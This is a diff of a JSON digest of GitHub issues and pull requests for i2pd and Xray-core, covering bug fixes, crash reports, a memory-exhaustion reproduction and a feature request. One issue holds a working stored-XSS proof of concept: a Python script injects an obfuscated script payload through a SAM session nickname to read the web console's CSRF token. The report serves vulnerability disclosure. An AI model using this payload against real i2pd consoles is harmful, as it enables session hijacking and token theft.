@@ -1,6 +1,6 @@
 {
- "generated_at": "2026-12-24T18:43:49Z",
- "since": "2026-12-22T18:43:49Z",
+ "generated_at": "2026-12-25T01:19:31Z",
+ "since": "2026-12-23T01:19:31Z",
  "repos": {
   "net4people/bbs": {
    "issues": [
@@ -34,6 +34,28 @@
   },
   "PurpleI2P/i2pd": {
    "issues": [
+    {
+     "number": 2724,
+     "title": "TunnelPool: clamp tunnel quantity in Reconfigure",
+     "is_pr": true,
+     "state": "closed",
+     "created_at": "2026-12-24T21:33:35Z",
+     "updated_at": "2026-12-24T21:52:21Z",
+     "user": "pobregat0",
+     "url": "https://github.com/PurpleI2P/i2pd/pull/2724",
+     "body": "The TunnelPool constructor clamps the inbound/outbound tunnel quantity to TUNNEL_POOL_MAX_*_QUANTITY (16), but Reconfigure() assigned the client-supplied value directly without that cap. A destination owner can therefore raise the quantity past the limit through an I2CP ReconfigureSession message, and the pool then keeps building tunnels without bound. Apply the same clamp as the constructor."
+    },
+    {
+     "number": 2725,
+     "title": "deb13u13: sign-in page works with Bitwarden's inline menu, upstream sync",
+     "is_pr": true,
+     "state": "closed",
+     "created_at": "2026-12-24T21:38:16Z",
+     "updated_at": "2026-12-24T21:38:24Z",
+     "user": "benerages",
+     "url": "https://github.com/PurpleI2P/i2pd/pull/2725",
+     "body": "Bitwarden reported the torrents sign-in page as interfering and turned off its inline menu. Also syncs the latest upstream changes.\n\n### Upstream\nSynced with PurpleI2P/i2pd `openssl` up to `af5ec421` (4 commits and 1 merge). Worth knowing:\n- I2CP: a session is stopped from the server's thread if the client doesn't create a LeaseSet in time. The destination's thread tried to join itself, i2pd could crash.\n- Torrents: queued requests that can't be served anymore are rejected, the peer waited for them.\n- Garlic (ECIES ratchet): the previous receive tagset expires when the peer uses the new one.\n\nOne conflict, in the ECIES ratchet: upstream and this fork both limit pending tagsets. The limits of this fork are kept (at least 128 messages before a next key, one pending tagset, replaceable after 180 seconds), only the later expiration is taken over. Upstream's own check for a next key that comes too early is left out.\n\n### Fixes\n- Torrents web: Bitwarden moves its inline menu to the top once per `<dialog>` in the page, open or not. With five of them two page scans within 5 seconds were enough for its warning. Closed dialogs are not part of the page anymore, only the sign-in dialog is left while signing in.\n- Garlic (ECIES ratchet): a pending tagset that was never used expires when it is replaced. The current one doesn't expire on its own anymore, so they could pile up.\n\n### Things to watch out for\n- Tags of the previous tagset are kept for 30 instead of 180 seconds, but only after the peer switched. Keys for tunnel build and lookup replies use the same timeout; those requests end after 30 and 17 seconds at most.\n\n### Tested\n- unit tests (amd64 build): all 19 pass, one of them new (`test-ratchet-next-key`). It fails with the previous expiration. Address and undefined behaviour sanitizers report nothing for it.\n- web UI in headless Chromium with a fake RPC backend: sign in and out, open and close the magnet and RPC dialogs (button, Escape, click outside), password generator. 4 of these 6 tests fail without the fix. They are not part of the repository, it has no JavaScript tests.\n- package upgrade from deb13u12 (amd64, container): locally edited config and a file in the datadir kept, same dependencies and files. Without network the daemon serves the console and the web UI, sign-in works, clean stop.\n\n### Not done\n- Not tested with the real Bitwarden extension. The cause is taken from its source code, and the warning is only calculated in the test.\n- No live network test, no arm64 build.\n- The I2CP and torrents changes from upstream have no test of their own.\n- The known issues listed in #3 are unchanged.\n\n🤖 Generated with [Claude Code](https://claude.com/claude-code)\n"
+    },
     {
      "number": 2723,
      "title": "Torrents - load queued blocks from disk",
@@ -88,50 +110,6 @@
      "user": "fishystock",
      "url": "https://github.com/PurpleI2P/i2pd/issues/2654",
      "body": "The i2pd webconsole renders SAM session nicknames directly into the page without escaping HTML characters.\nYou can leak the `token` easily from XSS; any consideration into adding a strict CSP to prevent attacks like this too?\n\n### Proof of Concept\n```py\nimport socket\n\nsock = socket.create_connection((\"127.0.0.1\", 7656))\nnick = \"<script>eval(atob('ZmV0Y2goJy8/cGFnZT1jb21tYW5kcycpLnRoZW4oaT0+aS50ZXh0KCkpLnRoZW4oaT0+YWxlcnQoYHhzcywgeW91ciBjc3JmIHRva2VuIGlzICR7aS5zcGxpdCgnPScpWzM5XS5zcGxpdCgnIicpWzBdfWApKQ=='))</script>\"\n\nsock.sendall(b\"HELLO VERSION MIN=3.0 MAX=3.3\\n\")\nprint(sock.recv(4096).decode().strip())\n\nsock.sendall(f\"SESSION CREATE STYLE=STREAM ID=1337 DESTINATION=TRANSIENT inbound.nickname={nick}\\n\".encode())\nprint(sock.recv(4096).decode().strip())\n\nsock.close()\n```\n\n<img width=\"600\" alt=\"image\" src=\"https://github.com/user-attachments/assets/3e88ebef-b15e-40b1-94ee-4113bebcd229\" />"
-    },
-    {
-     "number": 2719,
-     "title": "SSU2: honor ssu2.firewalled when clearing NAT error in peer test",
-     "is_pr": true,
-     "state": "closed",
-     "created_at": "2026-12-22T22:47:40Z",
-     "updated_at": "2026-12-22T22:48:31Z",
-     "user": "pobregat0",
-     "url": "https://github.com/PurpleI2P/i2pd/pull/2719",
-     "body": "ssu2.firewalled4/6 is meant to keep the router's network status Firewalled even when a peer test would report OK. IsForcedFirewalled was consulted on only one of the paths that set status OK (the msg 5 path in SSU2PeerTestSession::HandlePeerTest). Four other paths set OK without it: clearing a SymmetricNAT error in HandleAddress (v4 and v6), and the msg 4 handler both when not connected recently and when clearing a FullConeNAT error. A forced-firewalled router that first detected a NAT error could then flip to OK through these.\n\nGuard those four sites with IsForcedFirewalled too, so the option is honored."
-    },
-    {
-     "number": 2717,
-     "title": "I2CP: avoid reserved 0xFFFF when generating session ID",
-     "is_pr": true,
-     "state": "closed",
-     "created_at": "2026-12-22T21:59:28Z",
-     "updated_at": "2026-12-22T22:12:33Z",
-     "user": "pobregat0",
-     "url": "https://github.com/PurpleI2P/i2pd/pull/2717",
-     "body": "CreateSessionMessageHandler draws the 2-byte session ID with RAND_bytes but does not exclude 0xFFFF, which is the reserved \"no session\" value (the session constructor default and the guard in Terminate, HostLookupMessageHandler and elsewhere).\n\nOn that 1/65536 draw the session is inserted under 0xFFFF, but Terminate's `if (m_SessionID != 0xFFFF)` guard then skips RemoveSession, so the session and its identity stay registered until the router restarts (the next CreateSession for that identity is refused as a duplicate).\n\nRedraw while the value is 0xFFFF."
-    },
-    {
-     "number": 2718,
-     "title": "I2CP: validate private key length against key type in CreateLeaseSet2",
-     "is_pr": true,
-     "state": "closed",
-     "created_at": "2026-12-22T22:02:03Z",
-     "updated_at": "2026-12-22T22:10:17Z",
-     "user": "pobregat0",
-     "url": "https://github.com/PurpleI2P/i2pd/pull/2718",
-     "body": "In CreateLeaseSet2MessageHandler the per-key loop checks the wire length field (`offset + keyLen > len`) but the Set*EncryptionPrivateKey callees copy GetCryptoPrivateKeyLen(keyType) bytes, not keyLen. With keyLen smaller than the type's key length the memcpy reads past the current message into stale bytes of m_Payload (still inside the buffer, so no out-of-bounds, but not the client's data), silently corrupting the destination's encryption private key.\n\nRequire keyLen to match the key type's length before using it, the same way LeaseSet2 parsing checks GetCryptoPublicKeyLen; a mismatch or unknown type is rejected."
-    },
-    {
-     "number": 2716,
-     "title": "SSU2: reject I2NP and fragment blocks in more handshake states",
-     "is_pr": true,
-     "state": "closed",
-     "created_at": "2026-12-22T21:28:04Z",
-     "updated_at": "2026-12-22T21:39:15Z",
-     "user": "pobregat0",
-     "url": "https://github.com/PurpleI2P/i2pd/pull/2716",
-     "body": "Follow-up to 7896049. That commit rejects I2NP and fragment blocks in the TokenRequestReceived, SessionRequestReceived and SessionCreatedReceived states.\n\nHandlePayload is also reached before the session is established from ProcessRetry (TokenReceived), ProcessHolePunch (Introduced) and ProcessPeerTest (PeerTest). In those paths the payload is only AEAD-protected with a public intro key, so an I2NP, FirstFragment or FollowOnFragment block there would be handled pre-authentication. None of these three messages legitimately carries such blocks.\n\nThis extends the handshakeState check to cover TokenReceived, Introduced and PeerTest as well."
     }
    ],
    "comments": [
@@ -152,6 +130,127 @@
   },
   "XTLS/Xray-core": {
    "issues": [
+    {
+     "number": 7764,
+     "title": "XHTTP packet-up: a slow destination makes the server run out of memory during one upload",
+     "is_pr": false,
+     "state": "open",
+     "created_at": "2026-12-24T22:43:02Z",
+     "updated_at": "2026-12-24T22:45:05Z",
+     "user": "xqs233",
+     "url": "https://github.com/XTLS/Xray-core/issues/7764",
+     "body": "### Integrity requirements\n\n- [x] I have read all the comments in the issue template and ensured that this issue meet the requirements.\n- [x] I confirm that I have read the documentation, understand the meaning of all the configuration items I wrote, and did not pile up seemingly useful options or default values.\n- [x] I provided the complete config and logs, rather than just providing the truncated parts based on my own judgment.\n- [x] I searched issues and did not find any similar issues.\n- [x] The problem can be successfully reproduced in the latest Release\n\n### Description\n\nIn `packet-up`, one ordinary upload to a destination that reads slowly fills the memory of both the server and the client. With default settings, a server limited to 512 MB was killed after 16 seconds.\n\nThe client sends the next POST without waiting for responses. The server reads the whole body before it waits for a free place in the queue, so `scMaxBufferedPosts` does not limit how much is in memory.\n\nXray v26.12.22, Linux amd64, HTTP/2 on loopback, the destination does not read:\n\n| Time | Server RSS | Client RSS |\n|---|---|---|\n| 3 s | 124 MB | 98 MB |\n| 10 s | 350 MB | 327 MB |\n| 15 s | 511 MB | 492 MB |\n| 16 s | killed (out of memory) | 512 MB |\n\nRelated: #4100, #7568.\n\n### Reproduction Method\n\n1. Start the server and the client with the configs below.\n2. Start a destination that accepts a connection and does not read:\n   ```\n   python3 -c \"import socket,time; s=socket.create_server(('127.0.0.1',19000)); c=s.accept(); time.sleep(600)\"\n   ```\n3. Upload through the client:\n   ```\n   curl --socks5 127.0.0.1:11080 -T /dev/zero http://127.0.0.1:19000/\n   ```\n\n### Client config\n\n<details><pre><code>\n{\n  \"log\": {\n    \"loglevel\": \"debug\",\n    \"dnsLog\": true\n  },\n  \"inbounds\": [\n    {\n      \"listen\": \"127.0.0.1\",\n      \"port\": 11080,\n      \"protocol\": \"socks\"\n    }\n  ],\n  \"outbounds\": [\n    {\n      \"protocol\": \"vless\",\n      \"settings\": {\n        \"address\": \"127.0.0.1\",\n        \"port\": 18443,\n        \"id\": \"5056a429-1363-496e-b59f-00e20113ad88\",\n        \"encryption\": \"none\"\n      },\n      \"streamSettings\": {\n        \"network\": \"xhttp\",\n        \"security\": \"tls\",\n        \"tlsSettings\": {\n          \"pinnedPeerCertSha256\": \"eb09b1a658e40d65d548158e7e30e461acfdc9d8387dad85f7a8369f4261617e\"\n        }\n      }\n    }\n  ]\n}\n</code></pre></details>\n\n### Server config\n\n<details><pre><code>\n{\n  \"log\": {\n    \"loglevel\": \"debug\",\n    \"dnsLog\": true\n  },\n  \"inbounds\": [\n    {\n      \"listen\": \"127.0.0.1\",\n      \"port\": 18443,\n      \"protocol\": \"vless\",\n      \"settings\": {\n        \"clients\": [\n          {\n            \"id\": \"5056a429-1363-496e-b59f-00e20113ad88\"\n          }\n        ],\n        \"decryption\": \"none\"\n      },\n      \"streamSettings\": {\n        \"network\": \"xhttp\",\n        \"security\": \"tls\",\n        \"tlsSettings\": {\n          \"certificates\": [\n            {\n              \"certificate\": [\n                \"-----BEGIN CERTIFICATE-----\",\n                \"MIIBljCCAT2gAwIBAgIQU+Mt+Fabatb0/5DZtoTQkjAKBggqhkjOPQQDAjAmMREw\",\n                \"DwYDVQQKEwhYcmF5IEluYzERMA8GA1UEAxMIWHJheSBJbmMwHhcNMjYxMjI0MjE0\",\n                \"MDA2WhcNMjcwMzI0MjI0MDA2WjAmMREwDwYDVQQKEwhYcmF5IEluYzERMA8GA1UE\",\n                \"AxMIWHJheSBJbmMwWTATBgcqhkjOPQIBBggqhkjOPQMBBwNCAAQmItVpNct/Skxl\",\n                \"DPN4W2yjbeYKQl6qP0JD/25TZBhXUkNAvuNB5LBHlpa4TF1qjA7PvDrtqyMJMrFK\",\n                \"rpx5Ugw4o00wSzAOBgNVHQ8BAf8EBAMCBaAwEwYDVR0lBAwwCgYIKwYBBQUHAwEw\",\n                \"DAYDVR0TAQH/BAIwADAWBgNVHREEDzANggtleGFtcGxlLmNvbTAKBggqhkjOPQQD\",\n                \"AgNHADBEAiBDMbeLpA0UU1bjKwEdtrsqBwCbcBgiR+fttrqSL4xUlAIgUp2mvZn4\",\n                \"Z1eMLUJS/bT1eiGVKa1z6nzG3tc8WCrgb6A=\",\n                \"-----END CERTIFICATE-----\"\n              ],\n              \"key\": [\n                \"-----BEGIN RSA PRIVATE KEY-----\",\n                \"MIGHAgEAMBMGByqGSM49AgEGCCqGSM49AwEHBG0wawIBAQQgFEswkV4PILRM7yT5\",\n                \"bbwz8Wnx/Ch27jY7qCuPVb73uQKhRANCAAQmItVpNct/SkxlDPN4W2yjbeYKQl6q\",\n                \"P0J"
+    },
+    {
+     "number": 7765,
+     "title": "XHTTP client: Limit packet-up uploads without a response",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-24T22:43:18Z",
+     "updated_at": "2026-12-24T22:47:32Z",
+     "user": "xqs233",
+     "url": "https://github.com/XTLS/Xray-core/pull/7765",
+     "body": "Fixes #7764\n\nIn `packet-up`, the client sends the next POST without waiting for responses. This mode is needed behind proxies that read the whole request before forwarding it, such as nginx by default, and behind CDNs without streaming uploads. If the destination behind the server reads slowly, for example during a large upload, both the client and the server keep buffering.\n\nThis change allows at most `scMaxBufferedPosts` (30 by default) POSTs without a response per XHTTP session.\n\nThis only covers the client. The server still does not limit memory by itself.\n\nSimulated upload with default settings, the destination does not read, the server is limited to 512 MB:\n\n| | v26.12.22 | this PR |\n|---|---|---|\n| Server RSS after 10 s | 350 MB, growing | 91 MB, stable |\n| Client RSS after 10 s | 327 MB, growing | 63 MB, stable |\n| Server after 16 s | killed (out of memory) | running |\n\nUpload speed with simulated RTT:\n\n| RTT | POST size | v26.12.22 | this PR |\n|---|---|---|---|\n| 0 ms | 1 MB | 32.7 MB/s | 32.7 MB/s |\n| 200 ms | 1 MB | 4.87 MB/s | 4.87 MB/s |\n| 1500 ms | 1 MB | 0.62 MB/s | 0.62 MB/s |\n| 600 ms | 16 KB | 0.27 MB/s | 0.27 MB/s |\n| 1500 ms | 16 KB | 0.27 MB/s | 0.17 MB/s |\n\nThe last row is the trade-off: small posts with a very long RTT. A larger `scMaxBufferedPosts` on the client raises the limit.\n\nThese are local simulations on Linux over HTTP/2, not measurements through a real CDN. Speeds are the median of 3 runs.\n\nRelated to #4100 and #7568.\n\nFound, written and tested with the help of Claude Opus 5.6. I reviewed the change.\n"
+    },
+    {
+     "number": 7763,
+     "title": "[Feature Request] Optional per-user authorization for vlessRoute IDs in VLESS and UUID-based Hysteria",
+     "is_pr": false,
+     "state": "open",
+     "created_at": "2026-12-24T22:04:07Z",
+     "updated_at": "2026-12-24T22:04:07Z",
+     "user": "satanmaker",
+     "url": "https://github.com/XTLS/Xray-core/issues/7763",
+     "body": "Could VLESS and UUID-based Hysteria inbounds optionally restrict which `vlessRoute` values an authenticated user may request?\n\n**Use case.** One inbound serves two networks or paid upstreams, A (1001) and B (1002). Alice needs A, Bob needs B, and another user needs both under one identity and traffic counter. Adding an exit or changing one user's access should not require maintaining user lists in the global routing table.\n\n**Why not routing rules?** `user` + `vlessRoute` with a final deny works (tested below). [Lua](https://github.com/XTLS/Xray-core/blob/cb0b20ee851d7fd68a903756b0c6ae3cd6486349/app/router/lua.go#L131-L132) also sees both values. But either approach needs a separate policy mapping or a convention for encoding permissions in the user name. Even with dynamic rule updates, [user operations](https://github.com/XTLS/Xray-core/blob/cb0b20ee851d7fd68a903756b0c6ae3cd6486349/app/proxyman/command/command.proto#L13-L19) and routing updates have separate lifecycles. An account-level check would let a user be provisioned with their permissions in one operation, leaving route-to-outbound rules unchanged.\n\n**Proposed semantics** (field name illustrative):\n\n- Optional `\"allowedRoutes\": [1001, 1002]` on the inbound account, in both config and API. Omitted = current behavior; explicitly empty = deny all. Preserve that distinction on API round trips.\n- After authentication, before dispatch, check the presented 16-bit route against the **server-side account**. Reject unlisted values, including zero and the original UUID's route bytes, without falling through to another outbound or fallback. Listed values still undergo normal routing and destination restrictions.\n- No wire or client changes. This is not device identification: the client is free to request any ID, but cannot grant itself permission. No change for non-UUID Hysteria auth.\n\n<details>\n<summary>Reproduction on stock Xray 26.11.9 (676eaf6): 12 loopback HTTP requests</summary>\n\nTwo Xray processes, VLESS/TCP, no TLS, loopback only. Generate two distinct UUIDs for server clients with emails `alice` and `bob`. Use `blackhole` tagged `deny` first and two `freedom` outbounds A/B redirecting to separate local HTTP receivers. For this loopback test only, explicitly allow `127.0.0.1/32` in each `freedom` outbound's `finalRules`, then block everything else. Without this exception the initial local positive control timed out.\n\n```json\n[\n  {\"type\":\"field\",\"inboundTag\":[\"in\"],\"vlessRoute\":\"1001\",\"outboundTag\":\"A\"},\n  {\"type\":\"field\",\"inboundTag\":[\"in\"],\"vlessRoute\":\"1002\",\"outboundTag\":\"B\"},\n  {\"type\":\"field\",\"inboundTag\":[\"in\"],\"outboundTag\":\"deny\"}\n]\n```\n\nFor each account, use three client VLESS outbounds differing only in the third UUID group (`03e9`, `03ea`, `03eb`). Send one GET with a unique path through each via a dedicated local `dokodemo-door` TCP listener. Repeat after adding `\"user\":[\"alice\"]` to rule 1 and `\"user\":[\"bob\"]` to rule 2.\n\n| Server rules | User | 1001 | 1002 | 1003 |\n|---|---|---|---|---|\n| Route only | Alice | A | B | — |\n| Route only | Bob | A | B | — |\n| Route + user | Alice | A | — | — |\n| Route + user | Bob | — | B | — |\n\nA/B = matching path at that receiver and matching response. — = empty reply and no request at either receiver. This confirms existing routing behavior, not a bug or a test of the proposed field.\n\nA **separate integration run** on the same core used REALITY, TLS Vision, XHTTP, WebSocket and Hysteria2 ([route support](https://github.com/XTLS/Xray-core/pull/6375)). With static rules and no per-user match, 55/55 expected deliveries reached the intended exit; 0/35 negative attempts reached a receiver (old credentials, retired/unknown IDs, unavailable upstream). These were routing and authentication controls, not per-account route authorization.\n</details>\n"
+    },
+    {
+     "number": 7762,
+     "title": "SOCKS/mixed inbound: panic \"Calling IP() on a DomainAddress\" in handshake5 on UDP ASSOCIATE when settings.ip is \"\" (v26.11.9 and v26.12.22)",
+     "is_pr": false,
+     "state": "open",
+     "created_at": "2026-12-24T19:59:42Z",
+     "updated_at": "2026-12-24T19:59:42Z",
+     "user": "Belen007",
+     "url": "https://github.com/XTLS/Xray-core/issues/7762",
+     "body": "### Integrity requirements\n\n- [x] I have read all the comments in the issue template and ensured that this issue meet the requirements.\n- [x] I confirm that I have read the documentation, understand the meaning of all the configuration items I wrote, and did not pile up seemingly useful options or default values.\n- [x] I provided the complete config and logs, rather than just providing the truncated parts based on my own judgment.\n- [x] I searched issues and did not find any similar issues.\n- [x] The problem can be successfully reproduced in the latest Release\n\n### Description\n\nA `mixed`/`socks` inbound with `\"udp\": true` and `\"ip\": \"\"` (generated by panels such as 3x-ui when the IP field is left empty) panics and crashes the entire Xray process on the very first SOCKS5 `UDP ASSOCIATE` request. Plain TCP `CONNECT` works normally.\n\nHit twice on the same server on 2026-12-24:\n\n- Xray `26.11.9` (24 crashes between 00:43:00 and 00:44:42 UTC)\n- Xray `26.12.22` (`cb0b20e`, `go1.27.5 linux/amd64`, 7 crashes between 19:38:18 and 19:39:38 UTC)\n- OS: Ubuntu 22.04.5 LTS, kernel `7.0.14-24-pve`, amd64\n\n**Root cause (from source at `cb0b20e`):**\n\n- `infra/conf/common.go`: `Address.UnmarshalJSON` calls `net.ParseAddress(\"\")`, which returns `DomainAddress(\"\")` instead of `nil`.\n- `infra/conf/socks.go`: `if v.Host != nil { config.Address = v.Host.Build() }` sets `config.Address` to `DomainAddress(\"\")`.\n- `proxy/socks/protocol.go:206` (`handshake5`, `UDP ASSOCIATE`): calls `responseAddress.IP()` on `DomainAddress(\"\")` → `panic: Calling IP() on a DomainAddress.`\n\nRelated PR #7216 was closed without merging, but in practice `\"ip\": \"\"` passes config validation silently and then crashes the live server process on the first UDP packet. Empty `settings.ip` should be treated as unset (or checked with `Family().IsIP()` before calling `.IP()`).\n\n### Reproduction Method\n\n- Run the Server config below (`mixed` inbound with `\"ip\": \"\"` and `\"udp\": true`).\n\n- Run the Client config below (or any SOCKS5 client that supports UDP ASSOCIATE) and send any UDP packet through it (for example, a DNS query to `1.1.1.1:53` via the client).\n\n- The server Xray process immediately panics with `panic: Calling IP() on a DomainAddress.` and exits with code 2.\n\n### Client config\n\n```json\n{\n  \"log\": {\n    \"loglevel\": \"debug\",\n    \"dnsLog\": true\n  },\n  \"inbounds\": [\n    {\n      \"tag\": \"local-socks\",\n      \"listen\": \"127.0.0.1\",\n      \"port\": 10808,\n      \"protocol\": \"socks\",\n      \"settings\": {\n        \"auth\": \"noauth\",\n        \"udp\": true\n      }\n    }\n  ],\n  \"outbounds\": [\n    {\n      \"tag\": \"to-server-socks\",\n      \"protocol\": \"socks\",\n      \"settings\": {\n        \"servers\": [\n          {\n            \"address\": \"127.0.0.1\",\n            \"port\": 1080\n          }\n        ]\n      }\n    }\n  ]\n}\n```\n\n### Server config\n\n```json\n{\n  \"log\": {\n    \"loglevel\": \"debug\",\n    \"dnsLog\": true\n  },\n  \"inbounds\": [\n    {\n      \"tag\": \"mixed-in\",\n      \"listen\": \"127.0.0.1\",\n      \"port\": 1080,\n      \"protocol\": \"mixed\",\n      \"settings\": {\n        \"auth\": \"noauth\",\n        \"ip\": \"\",\n        \"udp\": true\n      },\n      \"sniffing\": {\n        \"enabled\": true,\n        \"destOverride\": [\"http\", \"tls\", \"quic\"],\n        \"routeOnly\": true\n      }\n    }\n  ],\n  \"outbounds\": [\n    {\n      \"tag\": \"direct\",\n      \"protocol\": \"freedom\"\n    }\n  ]\n}\n```\n\n### Client log\n\n```\nUDP DNS query (1.1.1.1:53) sent via SOCKS5 outbound to 127.0.0.1:1080; server closes the TCP control connection immediately on UDP ASSOCIATE due to panic (exit code 2).\n```\n\n### Server log\n\n```\n=== Xray 26.12.22 (cb0b20e, go1.27.5 linux/amd64) ===\npanic: Calling IP() on a DomainAddress.\n\ngoroutine 789 [running]:\ngithub.com/xtls/xray-core/common/net.domainAddress.IP(...)\n\tgithub.com/xtls/xray-core/common/net/address.go:172\ngithub.com/xtls/xray-core/proxy/socks.(*ServerSession).handshake5(0x29bf9511d58, {0x2601de0, 0x29bfb056ff0}, 0x1?, {0x25f3df0, 0x29bfb057080}, {0x26078a8, 0x29bfb056f60})\n\tgithub.com/xtls/xray-core/proxy/socks/protocol.go:"
+    },
+    {
+     "number": 7625,
+     "title": "WireGuard: Fix stack overrun in KernelTunSupported (capget v3 needs t…",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-11T11:31:56Z",
+     "updated_at": "2026-12-24T19:49:01Z",
+     "user": "xklonx",
+     "url": "https://github.com/XTLS/Xray-core/pull/7625",
+     "body": "**Title:** WireGuard: Fix stack overrun in KernelTunSupported (capget v3 needs two data structs)\n\n**Base:** `XTLS/Xray-core` `main`\n\n## Problem\n\n`proxy/wireguard/tun_linux.go` → `KernelTunSupported()` calls `capget(2)` with\n`_LINUX_CAPABILITY_VERSION_3` but passes a single `unix.CapUserData` (12 bytes).\nFor version 3 the kernel copies **two** `__user_cap_data_struct` (24 bytes)\n(see `capget(2)`: \"_LINUX_CAPABILITY_VERSION_3 … datap is a pointer to an array of two\nstructs\"), so 12 bytes are written past the variable on the goroutine stack.\n\nOn 32-bit ARM this overwrites a saved return address, and the process dies as soon as a\nWireGuard outbound is created:\n\n```\nfatal error: unknown caller pc\n… traceback did not unwind completely\n```\n\nwith the faulting pc inside `runtime.mallocgc*` called from `common.CreateObject`.\nObserved on Android 8 (armeabi-v7a). 64-bit builds happen to survive because the\noverrun lands in unused stack.\n\nIt is not a toolchain issue: the crash reproduces with go1.26 and go1.27, for\n`GOOS=android` and `GOOS=linux`.\n\n## Fix\n\nPass a two-element `[2]unix.CapUserData` as the kernel expects and read `Effective`\nfrom element 0.\n\n## Test\n\n`proxy/wireguard/tun_linux_test.go` (`//go:build linux`): compares the result with\n`CapEff` from `/proc/self/status` and calls the function repeatedly. On linux/arm the\ntest binary crashed before the fix and passes after it; passes on linux/amd64.\n`go vet` clean for linux/amd64 and linux/arm.\n\n🤖 Generated with [Claude Code](https://claude.com/claude-code)\n"
+    },
+    {
+     "number": 7761,
+     "title": "fix some cli issue",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-24T19:47:43Z",
+     "updated_at": "2026-12-24T19:47:43Z",
+     "user": "Fangliding",
+     "url": "https://github.com/XTLS/Xray-core/pull/7761",
+     "body": "<img width=\"1271\" height=\"716\" alt=\"image\" src=\"https://github.com/user-attachments/assets/fae09fc2-6a87-460a-b025-8b366c899e66\" />\n修复这人发的一堆犄角旮旯的cli问题\n<img width=\"1021\" height=\"730\" alt=\"image\" src=\"https://github.com/user-attachments/assets/2a0cdab9-6dd4-4123-9d9a-095ace7d2aa5\" />\n这种自动化发贴机用token浪费人的精力 还有别的AI pr占了大部分精力 都没啥力气研究真正有用的东西了。。。"
+    },
+    {
+     "number": 7751,
+     "title": "CLI: Reject empty command argument without panicking and fix unknown-command diagnostics",
+     "is_pr": true,
+     "state": "closed",
+     "created_at": "2026-12-24T05:20:27Z",
+     "updated_at": "2026-12-24T19:35:36Z",
+     "user": "Apartman36",
+     "url": "https://github.com/XTLS/Xray-core/pull/7751",
+     "body": "Fixes #7712\n\n### Summary\n- Guard `getArgsV4Compatible()` against empty `os.Args[1]` so invoking `xray \"\"` (or `xray \"\" -version`) does not panic with an index-out-of-range error.\n- Track matched parent commands as a slice (`used`) in `base.Execute()` instead of building and splitting a space-delimited `cmdName` string, so `CommandEnv.CommandName`, `help` suggestions, and subcommand help dispatch remain accurate even when an argument is empty or contains whitespace.\n- Quote empty, whitespace, control, quote, or invalid UTF-8 tokens in unknown-command and unknown-help-topic diagnostics via `formatArgs()`.\n- Add unit and subprocess CLI tests in `main/args_test.go` and `main/commands/base/help_test.go`.\n\n### Verification\n- `go vet ./main ./main/commands/base`\n- `go test -v ./main ./main/commands/base`\n"
+    },
+    {
+     "number": 7631,
+     "title": "Hysteria BBR: The bandwidth sampler counts the current packet twice",
+     "is_pr": false,
+     "state": "closed",
+     "created_at": "2026-12-12T21:15:47Z",
+     "updated_at": "2026-12-24T19:33:51Z",
+     "user": "MrTeeett",
+     "url": "https://github.com/XTLS/Xray-core/issues/7631",
+     "body": "### Integrity requirements\n\n- [x] I have read all the comments in the issue template and ensured that this issue meet the requirements.\n- [x] I confirm that I have read the documentation, understand the meaning of all the configuration items I wrote, and did not pile up seemingly useful options or default values.\n- [x] I provided the complete config and logs, rather than just providing the truncated parts based on my own judgment.\n- [x] I searched issues and did not find any similar issues.\n- [x] The problem can be successfully reproduced in the latest Release\n\n### Description\n\nOn Xray-core v26.11.9, the BBR bandwidth sampler records one extra packet's worth of bytes in flight for each ACK-eliciting packet.\n\n[quic-go](https://github.com/apernet/quic-go/blob/184d081eef3e9edd5cb7c0ddf2460c91f2e6adb1/internal/ackhandler/sent_packet_handler.go#L315-L325) includes the current packet in `bytesInFlight` before invoking `OnPacketSent`. [The BBR sender](https://github.com/XTLS/Xray-core/blob/v26.11.9/transport/internet/hysteria/congestion/bbr/bbr_sender.go#L454-L460) passes that value unchanged to [the sampler](https://github.com/XTLS/Xray-core/blob/v26.11.9/transport/internet/hysteria/congestion/bbr/bandwidth_sampler.go#L590-L595), which adds the packet size again.\n\nStarting with no bytes in flight, send two 1,200-byte packets without any intervening ACKs.\n\n| Packet | Expected bytes in flight | Recorded by the sampler |\n| --- | ---: | ---: |\n| 1 | 1,200 | 2,400 |\n| 2 | 2,400 | 3,600 |\n\nThe same pre-send vs. post-send mismatch affects the sender's idle check. On the first ACK-eliciting packet after an idle period, the callback already reports a nonzero count. An ACK-only packet can instead trigger the flag when there are no bytes in flight.\n\nThe deterministic test below reproduces the accounting error on v26.11.9 and main\n\n### Reproduction Method\n\n**Deterministic test**\n\nUse main branch, Go 1.27.0. Save this file as `transport/internet/hysteria/congestion/bbr/sampler_once_test.go`. It simulates the post-send values supplied by quic-go. No network connection is needed for this part.\n\n```go\npackage bbr\n\nimport (\n\t\"testing\"\n\t\"time\"\n\n\t\"github.com/apernet/quic-go/congestion\"\n)\n\nfunc TestSamplerCountsEachSentPacketOnce(t *testing.T) {\n\tconst size congestion.ByteCount = 1200\n\tb := NewBbrSender(DefaultClock{}, size, ProfileStandard)\n\tb.minRtt = 40 * time.Millisecond\n\tnow := b.clock.Now()\n\tfor pn := congestion.PacketNumber(1); pn <= 2; pn++ {\n\t\t// quic-go adds the new packet to the flight before calling OnPacketSent.\n\t\tflight := congestion.ByteCount(pn) * size\n\t\tb.OnPacketSent(now, flight, pn, size, true)\n\t\tgot := b.sampler.connectionStateMap.GetEntry(pn).sendTimeState.bytesInFlight\n\t\tif got != flight {\n\t\t\tt.Errorf(\"packet %d: sampler recorded %d bytes in flight, want %d\", pn, got, flight)\n\t\t}\n\t}\n}\n```\n\nFrom the repository root, run\n\n```sh\ngo test -buildvcs=false -mod=readonly -p 2 -count=1 -vet=all -v -run '^TestSamplerCountsEachSentPacketOnce$' ./transport/internet/hysteria/congestion/bbr\n```\n\nOutput on v26.11.9\n\n```text\n=== RUN   TestSamplerCountsEachSentPacketOnce\n    sampler_once_test.go:21: packet 1: sampler recorded 2400 bytes in flight, want 1200\n    sampler_once_test.go:21: packet 2: sampler recorded 3600 bytes in flight, want 2400\n--- FAIL: TestSamplerCountsEachSentPacketOnce (0.00s)\nFAIL\nFAIL\tgithub.com/xtls/xray-core/transport/internet/hysteria/congestion/bbr\t0.007s\nFAIL\n```\n\n**Local Hysteria 2 transfer**\n\nThe unmodified release logs the BBR profile but does not show per-packet `bytesInFlight` values.\n\nSave the two configs as `client.json` and `server.json`. All endpoints use loopback. The TLS key and authentication string are public test fixtures for this setup only.\n\nIn an empty directory, start the HTTP origin, 